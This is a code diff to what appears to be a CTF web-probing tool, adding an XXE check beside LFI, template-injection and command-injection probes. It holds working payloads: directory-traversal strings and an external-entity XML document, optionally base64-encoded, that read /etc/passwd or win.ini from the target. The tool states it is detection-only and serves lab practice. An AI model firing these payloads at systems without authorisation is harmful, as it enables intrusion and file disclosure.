@@ -1,11 +1,13 @@
 """
 Tests web guidés (« chocoscan webprobe ») : sur les paramètres trouvés, est-ce que ça réagit ?
 
-Trois familles, celles qui ouvrent le plus souvent une box sans CVE :
+Celles qui ouvrent le plus souvent une box sans CVE :
 
   lfi    le paramètre lit-il un fichier du serveur ? (/etc/passwd, win.ini, code source PHP)
   ssti   un calcul glissé dans un template est-il effectué ?
   cmd    un calcul glissé dans une commande système est-il effectué ? (en option : « sleep »)
+  xxe    le paramètre transporte du XML (brut ou en base64) : une entité externe lit-elle un
+         fichier du serveur ? (ex. BountyHunter : un rapport de bug encodé en base64)
 
 C'est de la détection seulement : on lit un fichier public du système ou on fait calculer une
 multiplication. Rien n'est écrit sur la cible et aucun shell n'est ouvert. L'exploitation reste
@@ -31,7 +33,13 @@ PARAM_RE = re.compile(r"[\w.\[\]-]{1,60}")
 # Fichiers statiques : leurs « ?v=3 » ne mènent à rien
 STATIC_EXT = (".js", ".mjs", ".css", ".png", ".jpg", ".jpeg", ".gif", ".svg", ".ico", ".woff", ".woff2", ".map")
 URL_SOURCES = ("urls", "arjun", "ffuf", "gobuster", "feroxbuster", "nikto", "manuel", "js")
-TESTS = ("lfi", "ssti", "cmd", "pyeval")
+TESTS = ("lfi", "ssti", "cmd", "pyeval", "xxe")
+
+XXE_FILES = [
+    ("/etc/passwd", r"root:[^:\n]*:0:0:"),
+    ("C:/Windows/win.ini", r"(?i)\[fonts\]|for 16-bit app support"),
+]
+_XML_ROOT = re.compile(r"<\s*([A-Za-z][\w:.-]*)")
 
 LFI = [
     ("../../../../../../../../etc/passwd", r"root:[^:\n]*:0:0:"),
@@ -46,6 +54,18 @@ SLEEP = 5
 
 def _set(pairs: list[tuple[str, str]], name: str, value: str) -> str:
     return urlencode([(k, value if k == name else v) for k, v in pairs])
+
+
+def _xml_or_b64(value: str) -> tuple[str, bool]:
+    """Contenu XML de `value` (brut, ou décodé en base64 comme BountyHunter) ; ("", False) sinon."""
+    stripped = value.strip()
+    if stripped.startswith("<"):
+        return value, False
+    try:
+        raw = base64.b64decode(stripped + "=" * (-len(stripped) % 4), validate=True).decode("utf-8", "replace")
+    except (ValueError, UnicodeDecodeError):
+        return "", False
+    return (raw, True) if raw.strip().startswith("<") else ("", False)
 
 
 class Target:
@@ -201,6 +221,24 @@ class Prober:
         for shown in (str(product), f"{product:,}"):
             if shown in r["text"] and shown not in baseline and payload not in r["text"]:
                 return self.hit(t, "pyeval", payload, r, f"{a}*{b} = {shown}")
+        return None
+
+    def xxe(self, t: Target, baseline: str) -> dict | None:
+        content, via_b64 = _xml_or_b64(t.original)
+        if not content:
+            return None
+        m = _XML_ROOT.search(content)
+        root = m.group(1) if m else "r"
+        for path, proof in XXE_FILES:
+            if re.search(proof, baseline):
+                continue                                    # déjà dans la page : ne prouve rien
+            payload_xml = (f'<?xml version="1.0"?><!DOCTYPE {root} '
+                          f'[<!ENTITY xxe SYSTEM "file://{path}">]><{root}>&xxe;</{root}>')
+            payload = base64.b64encode(payload_xml.encode()).decode() if via_b64 else payload_xml
+            r = self.fetch(t, payload)
+            m2 = re.search(proof, r["text"])
+            if m2:
+                return self.hit(t, "xxe", payload, r, m2.group(0))
         return None
 
     def run(self, t: Target, tests=TESTS) -> list[dict]:
